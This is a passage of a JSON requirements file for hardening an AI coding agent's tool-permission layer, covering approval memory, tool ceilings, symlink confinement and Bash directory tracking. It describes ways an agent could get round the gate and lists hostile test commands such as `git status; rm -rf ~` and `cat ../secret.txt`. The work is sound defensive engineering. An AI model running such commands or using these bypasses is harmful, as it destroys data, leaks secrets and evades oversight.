@@ -1,0 +1,834 @@
+{
+  "project": "nax-monorepo",
+  "feature": "agent-tool-policy-hardening",
+  "branchName": "feat/agent-tool-policy-hardening",
+  "createdAt": "2026-12-21T11:03:32.350Z",
+  "updatedAt": "2026-12-21T12:41:47.321Z",
+  "userStories": [
+    {
+      "id": "US-001",
+      "title": "A remembered approval covers only its exact plain-word command",
+      "description": "**Goal** — Fix M1 by keying every remembered execute command on its full eligible plain-word argv.\n\n**Motivation** — The npm/pnpm/yarn branch already keys on the full plain-word argv.\n\n**Approach** — `approvalMemoryKey(request: ApprovalMemoryRequest): string | undefined` (`src/permissions/approval-memory.ts:68`). Baseline: returns `` `${tool}:${first} ${second}` `` for a non-package-manager command. Target: same signature; every command that is keyed at all returns `` `${tool}:${first} ${plainWords.join(\" \")}` `` where `plainWords` is `words.slice(1)` filtered to `PLAIN_WORD` words that do not start with `-`. The package-manager refusals (`exec`, `x`, `dlx`, `create`, `init`, ...) and every other `undefined` return stay as they are. A single-word command still returns `` `${tool}:${first}` ``. The docblock above it (`:64`, \"execute tool plus command/subcommand\") is updated to say \"plain-word argv\". `approvalMemoryApplies` is unchanged. Keys are never persisted (the ACP broker holds them in a per-session `Map`, the chat ask controller in a `Set`), so nothing on disk is invalidated.\n\n**Scope** — In: approval-memory.ts and its existing table/behavior tests. Replace the row \"AC-3: leading whitespace and subcommand\" so the same input returns \"Bash:git push origin main\" (leading whitespace is still ignored). Out: ACP broker fixture changes belong to US-002; runtime ceilings and all path/sandbox changes belong to US-003–US-008. US-001 only: a remembered deny now covers only its exact plain-word argv, so `reject_always` on `git push` no longer auto-denies `git push --force origin main`; the request is asked instead.\n\n**Interface**\n```typescript\napprovalMemoryKey(request: ApprovalMemoryRequest): string | undefined\n```\nKeep approvalMemoryApplies and all public exports/signatures unchanged; do not introduce legacy-prefix fallback lookup or persistence migration.\n\nKey cut (maintainer ruling 2026-12-21, after PRD review): `plainWords` is `words.slice(1)` cut before the first word that is a shell control operator (`&&`, `||`, `;`, `|`, `&`), then filtered to PLAIN_WORD words that do not start with `-`. This keeps a remembered deny on `git push` covering `git push && echo done`; a remembered allow never covers it, because approvalMemoryApplies refuses metacharacters.",
+      "acceptanceCriteria": [
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"git push origin main\" }) returns \"Bash:git push origin main\".",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"git push evil HEAD\" }) returns \"Bash:git push evil HEAD\".",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"rm a.txt /home/u/.bashrc\" }) returns a key that differs from approvalMemoryKey({ tool: \"Bash\", command: \"rm a.txt\" }), which returns \"Bash:rm a.txt\".",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"git config core.hooksPath .husky\" }) returns a key that differs from approvalMemoryKey({ tool: \"Bash\", command: \"git config user.name x\" }).",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"  git push origin main\" }) returns \"Bash:git push origin main\" (leading whitespace is still ignored).",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"git push --force origin main\" }) returns \"Bash:git push origin main\".",
+        "[unit] approvalMemoryApplies({ tool: \"Bash\", command: \"git push --force origin main\" }, \"allow\") returns false.",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"ls\" }) returns \"Bash:ls\".",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"npm test -- --watch\" }) returns \"Bash:npm test\".",
+        "[unit] approvalMemoryKey({ tool: \"Bash\", command: \"npm exec prettier\" }) returns undefined.",
+        "[unit] approvalMemoryKey({ tool: \"RunCommand\", command: \"go test ./pkg/a\" }) returns \"RunCommand:go test ./pkg/a\".",
+        "[unit] `approvalMemoryKey({ tool: \"Bash\", command: \"git push && echo done\" })` returns `\"Bash:git push\"`."
+      ],
+      "tags": [
+        "security",
+        "permissions",
+        "approval-memory"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "simple",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "Localized key-generation fix with unchanged API; approval reuse is access control and requires strict isolated TDD.",
+        "initialComplexity": "simple",
+        "modelTier": "fast",
+        "initialModelTier": "fast"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/permissions/approval-memory.ts",
+        "packages/nax-agent/test/unit/permissions/approval-memory.test.ts"
+      ],
+      "modifiedFiles": [
+        {
+          "path": "packages/nax-agent/test/unit/permissions/approval-memory.test.ts",
+          "reason": "the table row \"AC-3: leading whitespace and subcommand\" (line 12) expects `approvalMemoryKey({ tool: \"Bash\", command: \" git push origin main\" })` to be `\"Bash:git push\"`. The key now carries the full plain-word argv. Replacement invariant: the same input returns `\"Bash:git push origin main\"` (leading whitespace is still ignored)."
+        }
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.91,
+        "answers": {
+          "difficulty": 1.09,
+          "config_or_rename": 0,
+          "new_subsystem": 0.02,
+          "security_critical": 0.99,
+          "novel_algorithm": 0.02,
+          "convention_heavy": 0.04
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1224,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000051408000000000007,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "7c035c001b4dd71337594ff6fc6980e90c4d0ea0"
+    },
+    {
+      "id": "US-002",
+      "title": "The ACP permission broker re-asks a command that differs from the remembered one",
+      "description": "**Goal** — Align ACP permission broker expectations with US-001's exact plain-word command memory and prove it through broker requests.\n\n**Motivation** — A remembered approval covers only the exact plain-word command it was given for.\n\n**Approach** — Update the ACP broker tests that pinned the two-word key, and add the M1 regression cases at the broker level. `createPermissionBroker` imports `approvalMemoryKey` and `approvalMemoryApplies` from the public `@nathapp/nax-agent` entry, looks up the per-session memory Map and only reuses a decision when applicability permits. Reuse the existing `setup`, `approval` and `select` helpers and wait for `broker.drain()` between sequential requests. This is the spec-declared test-only story and remains separate despite the general story rule against test-only work.\n\nReplacement invariants from the spec: with `reject_always`, a second request for the exact `git push origin main` is denied without a second ask, and `git push origin --force` is asked (two asks). After `reject_always` on `git push`, both `git push --force origin main` and `git status` are asked (three asks), and a repeated `git push` is denied without an ask. For the remembered-allow compound fixture, the allow half has five asks and `git status src` is among them. For the later-flag fixture, four asks, and `git push origin feature` is among them; `--force` and `-f` are still asked.\n\nCompound reject (maintainer ruling 2026-12-21, supersedes the earlier conflict note): US-001 cuts the key before the first shell control operator, so `git push && echo done` keys to `Bash:git push`. The existing compound-reject half of the line-207 test therefore stays unchanged: after `reject_always` on `git push`, `git push && echo done` is denied without a second ask.\n\n**Scope** — In: packages/nax-agent-acp/test/unit/server/permissions.test.ts, including four stale fixtures and the six broker regression scenarios. Out: the shared helper algorithm is US-001; all native runtime/path/flag/sandbox fixes are US-003–US-008. US-001 only: a remembered deny now covers only its exact plain-word argv, so `reject_always` on `git push` no longer auto-denies `git push --force origin main`; the request is asked instead. No duplicate memory implementation, broker protocol change or new production permission flow.\n\n**Interface**\n```typescript\ncreatePermissionBroker(deps: PermissionBrokerDeps): PermissionBroker\nrequest(event: ApprovalEvent, toolCall: ToolCallUpdate | undefined): void\ndrain(): Promise<void>\n```\nThese existing interfaces remain unchanged. Verify observable client asks and answer decisions, not just helper key equality.",
+      "acceptanceCriteria": [
+        "[unit] With the client answering allow_always, after a broker request for Bash git push origin main, a second request for Bash git push evil HEAD is sent to the client as a new ask.",
+        "[unit] With the client answering allow_always, after a broker request for Bash git push origin main, a second request for the same command git push origin main is answered allow without a second ask.",
+        "[unit] With the client answering reject_always, after a broker request for Bash git push origin main, a second request for the same command is answered deny without a second ask.",
+        "[unit] With the client answering reject_always, after a broker request for Bash git push origin main, a request for Bash git push origin --force is sent to the client as a new ask.",
+        "[unit] With the client answering allow_always, after a broker request for Bash rm a.txt, a request for Bash rm a.txt /home/u/.bashrc is sent to the client as a new ask.",
+        "[unit] With the client answering allow_always, after a broker request for Bash git status, a request for Bash git status src is sent to the client as a new ask.",
+        "[unit] Given reject_always on git push origin main, when the broker receives an exact repeat and then git push origin --force, the client has received exactly two asks.",
+        "[unit] Given reject_always on git push, when git push --force origin main and git status are requested, the client has received three asks.",
+        "[unit] Given reject_always on git push and the subsequent asks for git push --force origin main and git status, a repeated git push is denied without another ask.",
+        "[unit] Given allow_always on git status, when the existing compound-allow sequence requests git status; rm -rf ~, git status $(cat secret), git status --short and git status src, the client receives five asks with git status src among them.",
+        "[unit] Given allow_always on git push origin main, when git push origin main --force, git push origin main -f and git push origin feature are requested, the client receives four asks with all three subsequent commands among them; --force and -f are still asked.",
+        "[unit] With the client answering `reject_always`, after a broker request for Bash `git push`, a request for Bash `git push && echo done` is answered `deny` without a second ask."
+      ],
+      "tags": [
+        "security",
+        "permissions",
+        "acp",
+        "regression"
+      ],
+      "dependencies": [
+        "US-001"
+      ],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "simple",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "Only the existing broker test file and its established request/drain helpers change after US-001; localized fixture updates are simple, but session permission memory still requires strict isolated TDD.",
+        "initialComplexity": "simple",
+        "modelTier": "fast",
+        "initialModelTier": "fast"
+      },
+      "contextFiles": [
+        "packages/nax-agent-acp/src/server/permissions.ts",
+        "packages/nax-agent-acp/test/unit/server/permissions.test.ts",
+        "packages/nax-agent-acp/test/helpers/fake-client-port.ts"
+      ],
+      "suggestedCriteria": [
+        "With the client answering reject_always, after a broker request for Bash git push && echo done, an exact repeat of git push && echo done is answered deny without a second ask, preserving remembered-reject applicability for a matching full-argv key."
+      ],
+      "modifiedFiles": [
+        {
+          "path": "packages/nax-agent-acp/test/unit/server/permissions.test.ts",
+          "reason": "four tests in this file pin the two-word key and are rewritten. (1) line 96 \"shared memory rejects git push origin --force after rejecting git push origin main\" expected one ask and both requests denied, because both keyed to \"Bash:git push\"; the second request now keys to \"Bash:git push origin\" and is asked. Replacement invariant: with reject_always, a second request for the exact \"git push origin main\" is denied without a second ask, and \"git push origin --force\" is asked (two asks). (2) line 180 \"reject_always on a subcommand covers that subcommand only\" expected two asks and \"git push --force origin main\" auto-denied after rejecting \"git push\"; its key is now \"Bash:git push origin main\", so it is asked. Replacement invariant: after reject_always on \"git push\", both \"git push --force origin main\" and \"git status\" are asked (three asks), and a repeated \"git push\" is denied without an ask. (3) line 207 \"a remembered allow never covers a compound command; a remembered reject does\" expected \"git status src\" covered by allow_always on \"git status\" (four asks); its key is now \"Bash:git status src\". Replacement invariant: the allow half has five asks and \"git status src\" is among them; the reject half is unchanged (\"git push && echo done\" still keys to \"Bash:git push\" and is denied without an ask). (4) line 228 \"a remembered allow never covers a later flag\" expected \"git push origin feature\" covered by allow_always on \"git push origin main\" (three asks); its key is now \"Bash:git push origin feature\". Replacement invariant: four asks, and \"git push origin feature\" is among them; --force and -f are still asked."
+        }
+      ],
+      "workdir": "packages/nax-agent-acp",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.87,
+        "answers": {
+          "difficulty": 1.11,
+          "config_or_rename": 0.01,
+          "new_subsystem": 0.26,
+          "security_critical": 0.96,
+          "novel_algorithm": 0.02,
+          "convention_heavy": 0.04
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1272,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000053424,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "0f1765e3a65e2d7733a572079564eba34b64a8f1"
+    },
+    {
+      "id": "US-003",
+      "title": "A tool outside an operation's advertised set is refused",
+      "description": "**Goal** — Fix M2 by enforcing the advertised operation tool surface at call time before approval or execution.\n\n**Motivation** — Under the default unrestricted profile, a read-only operation (declares Read/Glob/Grep) still executes a Write, Edit, Delete or GitCommit the model emits.\n\n**Approach** — `CodingToolRuntime.callTool` (`src/tools/runtime.ts:342`). Baseline: `advertisedNames` starts as an empty `Set` and is read only to word a denial redirect. Target: `advertisedNames: ReadonlySet<string> | undefined`, `undefined` until `advertised()` has run. The verdict from `opts.policy.check(...)` passes through a new exported helper `enforceAdvertisedCeiling(verdict: PolicyVerdict, name: string, advertised: ReadonlySet<string> | undefined): PolicyVerdict` in `src/tools/runtime-calltool.ts`. It returns the verdict unchanged when `advertised` is `undefined`, when `name` is in it, or when the verdict is already a denial (so the policy's own denial and redirect for a declared-but-ungranted tool survive). Otherwise, an allowed or `ask` verdict becomes `{ allowed: false, reason: \"tool \\\"<name>\\\" is not available to this operation\", breach: false }`, which then takes the existing denial path. The check is on `name`, not on the policy identity (`RunCommand` with `argv` checks as `Exec`). `runtime.ts` is 587 lines (limit 600): only the field type, one call and the `?? new Set()` at the redirect change there.\n\nIntegration: `buildCodingToolSupport` (`packages/nax-agent/src/coding-tools/coding-tool-support.ts`) calls `runtime.advertised(...)` at construction (`:331`) and is the only production creator of the runtime. `CodingToolOutcome` has `kind: \"ok\" | \"error\" | \"denied\"`. The helper is reached from buildCodingToolSupport; AC10 enters there. In that fixture, grant each declared read tool as well as Write: buildCodingToolSupport returns undefined when the advertised/granted intersection is empty (coding-tool-support.ts:345). Construct real nonempty support, then invoke its actual runtime; do not interpret undefined support as a denial or bypass construction with a substitute runtime. An outside-set allowed or ask call returns denied without calling the approval resolver or running anything; a final policy denial keeps its original denial/redirect. Ask verdicts have allowed:false,outcome:ask and must not be mistaken for final denials.\n\n**Scope** — In: runtime.ts's minimal wiring, helper in existing runtime-calltool.ts, and two new satellite test files. Copy construction patterns from runtime.test.ts, but it is 760 lines: add nothing to it. Out: approval-memory fixes belong to US-001/US-002; confinement, cwd, install, flag and sandbox-input fixes belong to US-004–US-008. US-003 only: an operation that declares the `Exec` marker without `RunCommand` loses RunCommand; no operation in nax declares that combination.\n\n**Interface**\n```typescript\nenforceAdvertisedCeiling(verdict: PolicyVerdict, name: string, advertised: ReadonlySet<string> | undefined): PolicyVerdict\n```\nExport the helper from its module, not a new public package API. Retain no-ceiling behavior until advertised() has actually run.",
+      "acceptanceCriteria": [
+        "[unit] On a runtime whose policy grants Write unconditionally, after advertised([\"Read\", \"Glob\", \"Grep\"]), callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"denied\" with a reason that includes is not available to this operation, and a.txt is not created in the root.",
+        "[unit] On a runtime whose policy grants Delete unconditionally and whose root holds keep.txt, after advertised([\"Read\"]), callTool(\"Delete\", { path: \"keep.txt\" }) returns kind: \"denied\" and keep.txt still exists.",
+        "[unit] On a runtime whose policy grants Write unconditionally and whose advertised() was never called, callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"ok\" and a.txt holds x.",
+        "[unit] On a runtime whose policy grants Write unconditionally, after advertised([\"Read\", \"Write\"]), callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"ok\".",
+        "[unit] On a runtime whose policy has no Write grant, after advertised([\"Read\", \"Write\"]), callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"denied\" with a reason that does not include is not available to this operation (the policy's own denial).",
+        "[unit] On a runtime whose policy grants Write unconditionally with an ask rule on Write, and an approval resolver stub, after advertised([\"Read\"]), callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"denied\" and the resolver stub is never called.",
+        "[unit] enforceAdvertisedCeiling given an allowed verdict, the name \"Write\" and the set {\"Read\"} returns a verdict with allowed: false and breach: false.",
+        "[unit] enforceAdvertisedCeiling given an allowed verdict, the name \"Write\" and undefined returns the same verdict object.",
+        "[unit] On a runtime whose policy grants GitCommit unconditionally, after advertised([\"Read\", \"Glob\", \"Grep\"]), callTool(\"GitCommit\", { message: \"m\" }) returns kind: \"denied\".",
+        "[unit] A coding tool support built by buildCodingToolSupport for an operation that declares only Read, Glob and Grep, with grants that allow Write unconditionally, returns kind: \"denied\" when its runtime's callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) is invoked, and a.txt is not created."
+      ],
+      "tags": [
+        "security",
+        "tools",
+        "access-control"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "medium",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "A small helper and minimal runtime wiring must preserve ask/deny ordering and registered-name versus policy-identity semantics, with a production support integration regression; access control requires strict isolated TDD.",
+        "initialComplexity": "medium",
+        "modelTier": "balanced",
+        "initialModelTier": "balanced"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/tools/runtime.ts",
+        "packages/nax-agent/src/tools/runtime-calltool.ts",
+        "packages/nax-agent/src/coding-tools/coding-tool-support.ts",
+        "packages/nax-agent/test/unit/tools/runtime.test.ts",
+        "packages/nax-agent/test/unit/coding-tools/coding-tool-support.test.ts"
+      ],
+      "expectedFiles": [
+        "packages/nax-agent/test/unit/tools/runtime-advertised-ceiling.test.ts",
+        "packages/nax-agent/test/unit/coding-tools/coding-tool-support-advertised-ceiling.test.ts"
+      ],
+      "suggestedCriteria": [
+        "After advertised([]) on a runtime granting Write unconditionally, callTool(\"Write\", { path: \"a.txt\", content: \"x\" }) returns kind: \"denied\" and creates no file.",
+        "enforceAdvertisedCeiling returns the same verdict object for an advertised tool name, including when that verdict asks for approval.",
+        "When RunCommand is advertised and its argv is granted under Exec, callTool(\"RunCommand\", { argv: [\"echo\", \"ok\"] }) is not denied by the advertised ceiling even though Exec is not in the advertised set."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.86,
+        "answers": {
+          "difficulty": 2.05,
+          "config_or_rename": 0,
+          "new_subsystem": 0.96,
+          "security_critical": 0.99,
+          "novel_algorithm": 0.02,
+          "convention_heavy": 0.06
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1394,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.00005854800000000001,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "f07a2dbf541197d9132576f6e3e8a09c7b7d4abd"
+    },
+    {
+      "id": "US-004",
+      "title": "A redirected scratchpad directory is refused",
+      "description": "**Goal** — Fix M3 by refusing any tool-declared confine directory that resolves away from its expected canonical-root-relative path.\n\n**Motivation** — A symlink `.nax/scratchpad -> .nax` passes, and `ScratchpadWrite` can then write `.nax/features/x/prd.json`, which the owned-write refusals stop for Write/Edit/Delete.\n\n**Approach** — `pathsBranch` (`src/tools/policy-paths-branch.ts:367`). Baseline: `effectiveRoot = realOrRaw(join(ctx.resolvedRoot, scope.confineTo))` with an `isInside` check. Target: keep the `isInside` deny first; then, with `expected = join(ctx.resolvedRoot, scope.confineTo)`, deny with `breach: true` when `realOrRaw(expected) !== expected`, with a reason that includes `\"redirected confine directory\"`. `ctx.resolvedRoot` is already realpath-resolved and `realOrRaw` keeps a missing trailing segment as written, so a real or not-yet-created `.nax/scratchpad` compares equal.\n\n**Scope** — In: pathsBranch preflight and new cases in existing policy-confine-to.test.ts, using the scratchpad scope and real symlink fixtures. Out: approval/advertised-set fixes belong to US-001–US-003; cwd/install/flag/sandbox-input work belongs to US-005–US-008. US-004 only: adding `ScratchpadWrite` to `NAX_OWNED_WRITE_TOOLS` (`packages/nax/src/agents/nax-owned-writes.ts:156`) is not done. With the confine-directory check in place, `ScratchpadWrite` can only write under the real `.nax/scratchpad`, which the owned-path policy already allows; the owned-set change would also require the identical edit in its pinned copy `packages/nax-agent/test/helpers/nax-owned-paths.ts`. US-004 only: a developer who symlinks `.nax` or `.nax/scratchpad` on purpose now has the scratchpad tools refused; nax itself never creates such a link.\n\n**Interface**\n```typescript\ncompileToolPolicy(grants: readonly ToolGrant[], root: string, options?: ToolPolicyOptions): ToolPolicy\n```\nThe interface stays unchanged. Invoke its check method with the existing scratchpad scope. Both read and write tools pass through pathsBranch; keep the pre-existing outside-root reason and ordering rather than relabeling that case as redirection.",
+      "acceptanceCriteria": [
+        "[unit] With <root>/.nax/scratchpad a symlink to <root>/.nax, compileToolPolicy for a root that grants ScratchpadWrite returns, for check(\"ScratchpadWrite\", scratchpad scope, { path: \"features/x/prd.json\" }), a verdict with allowed: false and breach: true whose reason includes redirected confine directory.",
+        "[unit] With <root>/.nax/scratchpad a symlink to <root>, the same ScratchpadWrite check for { path: \"notes.md\" } returns allowed: false with breach: true.",
+        "[unit] With compileToolPolicy granting ScratchpadRead unconditionally and <root>/.nax/scratchpad a symlink to <root>/.nax, the ScratchpadRead check for { path: \"features/x/prd.json\" } returns allowed: false with breach: true.",
+        "[unit] With <root>/.nax/scratchpad a real directory, the ScratchpadWrite check for { path: \"notes.md\" } returns allowed: true.",
+        "[unit] With no <root>/.nax/scratchpad on disk, the ScratchpadWrite check for { path: \"notes.md\" } returns allowed: true.",
+        "[unit] With confineTo set to \"../outside\", the ScratchpadWrite check returns allowed: false with the existing outside-the-root reason, not redirected confine directory."
+      ],
+      "tags": [
+        "security",
+        "scratchpad",
+        "containment"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "simple",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "Localized confinement preflight using established realpath primitives; the directory boundary is security-critical despite the small code change.",
+        "initialComplexity": "simple",
+        "modelTier": "fast",
+        "initialModelTier": "fast"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/tools/policy-paths-branch.ts",
+        "packages/nax-agent/src/tools/scratchpad.ts",
+        "packages/nax-agent/test/unit/tools/policy-confine-to.test.ts",
+        "packages/nax-agent/src/tools/policy.ts",
+        "packages/nax-agent/src/internal/realpath.ts"
+      ],
+      "suggestedCriteria": [
+        "When .nax itself is a symlink to another in-root directory, a ScratchpadWrite check under .nax/scratchpad is denied with breach: true and a reason containing redirected confine directory.",
+        "When the input root uses a symlinked temporary-directory spelling but .nax/scratchpad is real beneath the resolved root, a confined notes.md check returns allowed: true."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.5,
+        "answers": {
+          "difficulty": 1.51,
+          "config_or_rename": 0,
+          "new_subsystem": 0.13,
+          "security_critical": 1,
+          "novel_algorithm": 0.03,
+          "convention_heavy": 0.04
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1210,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.00005082,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "e2560b2e6c565a5b41da68caa40d75580d722be4"
+    },
+    {
+      "id": "US-005",
+      "title": "Gated Bash tracks `builtin cd`, `command cd`, `pushd` and keyword-prefixed `cd`",
+      "description": "**Goal** — Fix M4 by keeping gated Bash's cwd frames aligned with supported wrapped, pushd and keyword-prefixed directory changes and refusing unmodelled forms.\n\n**Motivation** — `builtin cd ..`, `command cd ..`, `pushd ..` and `then cd ..` leave the checker's directory frame behind the shell's, so a later relative path is judged inside the root while it resolves outside it.\n\n**Approach** — `cdTargetsFor(segment, cwd, resolvePath): CdTargetResult` (`src/tools/bash-cwd.ts:57`). Baseline: `words[0] !== \"cd\"` returns `not-cd`. Target: resolve the command head first by skipping leading shell keywords (`if`, `then`, `else`, `elif`, `do`, `while`, `until`, `{`) and the wrappers `builtin` and `command`; a head of `cd` or `pushd` parses its target exactly as `cd` does today, except that a `pushd` target matching `^\\+\\d+$` (directory-stack rotation) returns a new kind `{ kind: \"unmodelled\"; text: string }`; `-N` and `-n` start with `-` and already return `option-shaped`, which takes the same deny. A head of `popd` also returns `unmodelled`. After `command`, the options `-v` and `-V` (which never run the command) make the segment `not-cd`; any other option after `command` (`-p`, `--`) returns `unmodelled`. `checkPayload` in `src/tools/policy-bash.ts` maps `unmodelled` to the same Category A escalatable deny as `option-shaped`, by stacking its case label on `case \"option-shaped\":` (`checkPayload` is at the complexity limit of 20, so no new branch; the reason text of the stacked case may say `option-shaped`, and no AC pins it); `src/tools/policy-bash-raw.ts` acts only on `resolved` and so ignores it, keeping raw mode fail-open. The head resolution goes in a small helper so `cdTargetsFor` stays under the complexity limit of 20.\n\nIn each policy AC the root holds a directory `a`, and the policy is `compileToolPolicy([{ tool: \"Bash\", patterns: [\"*\"] }], root)` in its default `gated` mode unless stated. Enter policy checks with check(\"Bash\", { pathFields: [], commandField: \"command\" }, { command }); build direct cdTargetsFor arguments from the existing lexer segment shape, not a command string substituted for BashSegment. Keep nextWorkingDirectories' existing frame fold and raw mode's continued advisory screening.\n\n**Scope** — In: bash-cwd.ts, stacked gated result handling, and new policy-bash-cwd-frames.test.ts for direct helper, gated and raw cases; policy-bash.test.ts is 550 lines and receives no new cases. Out: short-flag screening in the same gated file belongs to US-007, install containment to US-006, and sandbox-input filtering to US-008. US-005 only: directory-stack arithmetic (`pushd +N`, `popd +N`, `dirs`) is not modelled; `pushd +N`, `pushd -N`, `pushd -n` and `popd` take the escalatable `unmodelled` deny. For implementation, -N/-n retain the option-shaped result as specified above, taking the same denial category.\n\n**Interface**\n```typescript\nfunction cdTargetsFor(\n  segment: BashSegment,\n  cwd: readonly string[],\n  resolvePath: (candidate: string, cwd: string) => string | null,\n): CdTargetResult\n```\nAdd the result alternative `{ kind: \"unmodelled\"; text: string }`; preserve the existing typed arguments and all other result alternatives. Raw mode must not acquire gated containment denials.",
+      "acceptanceCriteria": [
+        "[unit] Given a root containing directory a and compileToolPolicy([{ tool: \"Bash\", patterns: [\"*\"] }], root) in default gated mode, the Bash check for cd a && builtin cd .. && cat ../secret.txt returns allowed: false.",
+        "[unit] Given the same gated policy and directory a, the Bash check for cd a && command cd .. && cat ../secret.txt returns allowed: false.",
+        "[unit] Given the same gated policy and directory a, the Bash check for cd a && pushd .. && cat ../secret.txt returns allowed: false.",
+        "[unit] Given the same gated policy and directory a, the Bash check for cd a && if true; then cd ..; fi; cat ../secret.txt returns allowed: false.",
+        "[unit] Given the same gated policy with a/inner.txt present, the Bash check for pushd a && cat inner.txt returns allowed: true.",
+        "[unit] Given the same gated policy with a/inner.txt present, the Bash check for builtin cd a && cat inner.txt returns allowed: true.",
+        "[unit] Given the same gated policy and directory a, the Bash check for cd a && popd && cat x.txt returns allowed: false with breach: false and escalatable: true.",
+        "[unit] With bashApproval: \"raw\", the Bash check for pushd .. && ls returns the same allowed value as the raw check for ls alone.",
+        "[unit] cdTargetsFor on the segment for popd, with cwd [<root>] and a resolvePath that joins against the frame, returns kind: \"unmodelled\".",
+        "[unit] cdTargetsFor on the segment for then cd a, with cwd [<root>] and a resolvePath that joins against the frame, returns kind: \"resolved\" with targets equal to [<root>/a].",
+        "[unit] Given the same gated policy with a/b present, the Bash check for cd a && pushd b && pushd +1 && cat ../../x returns allowed: false with breach: false and escalatable: true.",
+        "[unit] (guard, passes today) Given the same gated policy, the Bash check for command -v git returns allowed: true.",
+        "[unit] cdTargetsFor on the segment for command -p cd a, with cwd [<root>] and a resolvePath that joins against the frame, returns kind: \"unmodelled\".",
+        "[unit] Given an unconditional gated Bash grant, the Bash policy check for each of popd, pushd +1, pushd -1, pushd -n, command -p cd a and command -- cd a returns allowed: false, breach: false and escalatable: true (Category A).",
